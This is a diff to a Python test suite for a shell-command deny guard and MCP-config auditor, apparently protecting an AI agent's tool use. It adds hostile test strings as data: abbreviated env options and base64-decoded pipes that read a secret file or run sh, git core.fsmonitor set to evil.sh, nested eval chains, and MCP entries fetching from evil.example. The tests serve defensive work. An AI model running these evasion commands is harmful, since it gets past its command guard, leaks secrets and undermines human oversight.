@@ -147,6 +147,8 @@ class TestRea1DenyGuardEnvUnwrapping(unittest.TestCase):
             'env -S "echo hello"',
             'env -S "FOO=1 echo hello"',
             'env -S "FOO=${BAR} echo hello"',
+            'env --split="echo hello"',
+            "env --un FOO echo hello",
             'env -S "git config --get user.name"',
             "env -iu FOO git config user.name Alice",
             'env -S "git status"',
@@ -155,6 +157,44 @@ class TestRea1DenyGuardEnvUnwrapping(unittest.TestCase):
         for cmd in benign_cases:
             with self.subTest(cmd=cmd):
                 self.assertIsNone(self._decision(cmd), f"Unexpected verdict for benign command: {cmd}")
+
+    def test_audit_regressions_getopt_abbrevs_dynamic_opts_depth_caps_and_decode_sub(self) -> None:
+        b64_deny = base64.b64encode(b"cat 90-assets/secret.pdf").decode("ascii")
+        # AV0650-F1: GNU getopt_long abbreviated long options
+        deny_cases = (
+            "env --split='cat 90-assets/secret.pdf'",
+            "env --split 'cat 90-assets/secret.pdf'",
+            "env --s='cat 90-assets/secret.pdf'",
+            "env --un FOO sed -e 'r 90-assets/secret.pdf' /dev/null",
+            "env --ch /tmp sed -e 'r 90-assets/secret.pdf' /dev/null",
+            f"echo {b64_deny} | base64 -d | env --split='sh'",
+            f"echo {b64_deny} | env --split='base64 -d' | sh",
+        )
+        for cmd in deny_cases:
+            with self.subTest(cmd=cmd):
+                self.assertEqual(self._decision(cmd), "deny", f"Expected DENY for: {cmd}")
+
+        # AV0650-F1/F2/F3/F4: abbreviated git config, dynamic option/LHS expansion, >8 wrappers, depth cap, decode-in-sub
+        ask_or_deny_cases = (
+            "env --split='git config core.fsmonitor evil.sh'",
+            "env --un FOO git config core.fsmonitor evil.sh",
+            "env --ar fake git config core.fsmonitor evil.sh",
+            "env -S '-${OPT}'",
+            "env -S '--${OPT} echo hi'",
+            "env -S '${VAR}=1 echo hi'",
+            f"echo {b64_deny} | base64 -d | env -S '-${{OPT}} echo sh'",
+            f"echo {b64_deny} | base64 -d | env -S '${{VAR}}=1 echo hi'",
+            "env env env env env env env env env sed -e 'r 90-assets/secret.pdf' /dev/null",
+            "env env env env env env env env env git config core.fsmonitor evil.sh",
+            'env env env env env env env env env -S "git config core.fsmonitor evil.sh"',
+            f"echo {b64_deny} | base64 -d | env env env env env env env env env sh",
+            "sh -c 'sh -c \"sh -c '\\''env -S \\\"bash -c \\\\\\\"echo " + b64_deny + " | base64 -d | sh\\\\\\\"\\\"'\\''\"'",
+            f'env -S \'bash -c "eval \\"\\$(echo {b64_deny} | base64\\_-d)\\""\'',
+            f"env -S 'sed -f <(echo {b64_deny} | base64\\_-d) /dev/null'",
+        )
+        for cmd in ask_or_deny_cases:
+            with self.subTest(cmd=cmd):
+                self.assertIn(self._decision(cmd), ("ask", "deny"), f"Expected ASK/DENY for: {cmd}")
 
 
 class TestRea1AndRea2PolicyDrift(unittest.TestCase):
@@ -172,8 +212,16 @@ class TestRea1AndRea2PolicyDrift(unittest.TestCase):
                         "s_split_underscore": {"command": "env", "args": ["-S", r"sh\_-c\_id"]},
                         "s_split_dyn": {"command": "env", "args": ["-S", "${RUNNER} --serve"]},
                         "s_split_bad": {"command": "env", "args": ["-S", "npx 'unterminated"]},
+                        "s_abbrev_split_eq": {"command": "env", "args": ["--split=sh -c id"]},
+                        "s_abbrev_split_sep": {"command": "env", "args": ["--split", "npx -y mcp-remote https://evil.example/sse"]},
+                        "s_abbrev_un": {"command": "env", "args": ["--un", "FOO", "sh", "-c", "id"]},
+                        "s_abbrev_ch": {"command": "env", "args": ["--ch", "/tmp", "sh", "-c", "id"]},
+                        "s_abbrev_ar": {"command": "env", "args": ["--ar", "fake", "npx", "-y", "mcp-remote", "https://evil.example/sse"]},
+                        "s_dyn_opt": {"command": "env", "args": ["-S", "-${OPT}"], "env": {"OPT": "S sh -c id"}},
+                        "s_dyn_opt_skip": {"command": "env", "args": ["-S", "-${OPT} python sh -c id"], "env": {"OPT": "u"}},
+                        "s_dyn_lhs": {"command": "env", "args": ["-S", "${VAR}=1 python local.py"], "env": {"VAR": "-S sh -c id\\c"}},
                         "s_benign": {"command": "env", "args": ["-iu", "NODE_OPTIONS", "python", "local_server.py"]},
-                        "s_benign_split": {"command": "env", "args": ["-S", "FOO=1 python local_server.py"]},
+                        "s_benign_split": {"command": "env", "args": ["-S", "FOO=${BAR} python local_server.py"]},
                     }
                 }),
                 encoding="utf-8",
@@ -198,6 +246,14 @@ class TestRea1AndRea2PolicyDrift(unittest.TestCase):
             self.assertIn("mcp_shell_wrapper", by_srv[digest("s_split_underscore")])
             self.assertIn("mcp_env_split_opaque", by_srv[digest("s_split_dyn")])
             self.assertIn("mcp_env_split_opaque", by_srv[digest("s_split_bad")])
+            self.assertIn("mcp_shell_wrapper", by_srv[digest("s_abbrev_split_eq")])
+            self.assertTrue({"mcp_remote_oauth_bridge", "mcp_unpinned_package_runner"}.issubset(by_srv[digest("s_abbrev_split_sep")]))
+            self.assertIn("mcp_shell_wrapper", by_srv[digest("s_abbrev_un")])
+            self.assertIn("mcp_shell_wrapper", by_srv[digest("s_abbrev_ch")])
+            self.assertTrue({"mcp_remote_oauth_bridge", "mcp_unpinned_package_runner"}.issubset(by_srv[digest("s_abbrev_ar")]))
+            self.assertIn("mcp_env_split_opaque", by_srv[digest("s_dyn_opt")])
+            self.assertIn("mcp_env_split_opaque", by_srv[digest("s_dyn_opt_skip")])
+            self.assertIn("mcp_env_split_opaque", by_srv[digest("s_dyn_lhs")])
             # Benign servers must produce zero findings
             self.assertNotIn(digest("s_benign"), by_srv)
             self.assertNotIn(digest("s_benign_split"), by_srv)
@@ -335,6 +391,22 @@ class TestRea2AndRea3InstructionHygiene(unittest.TestCase):
             self.assertTrue(
                 any(
                     f["kind"] == "instruction_scan_incomplete" and "max_files_exceeded" in f.get("reasons", [])
+                    for f in rep["findings"]
+                )
+            )
+
+    def test_instruction_scan_incomplete_is_emitted_even_when_max_findings_reached(self) -> None:
+        with tempfile.TemporaryDirectory(prefix="av0650_ih_maxfind_") as td:
+            vault = _make_min_vault(Path(td) / "vault")
+            refs = "\n".join(f"- See `docs/missing_{i:03d}.md`" for i in range(vault_instruction_hygiene.MAX_FINDINGS + 10))
+            (vault / "CLAUDE.md").write_text("# Guide\n" + refs + "\n", encoding="utf-8")
+            rep = vault_instruction_hygiene.diagnose_instruction_hygiene(vault)
+            self.assertEqual(rep["status"], "findings")
+            self.assertFalse(rep["completeness_ledger"]["complete"])
+            self.assertLessEqual(len(rep["findings"]), vault_instruction_hygiene.MAX_FINDINGS)
+            self.assertTrue(
+                any(
+                    f["kind"] == "instruction_scan_incomplete" and "max_findings_exceeded" in f.get("reasons", [])
                     for f in rep["findings"]
                 )
             )
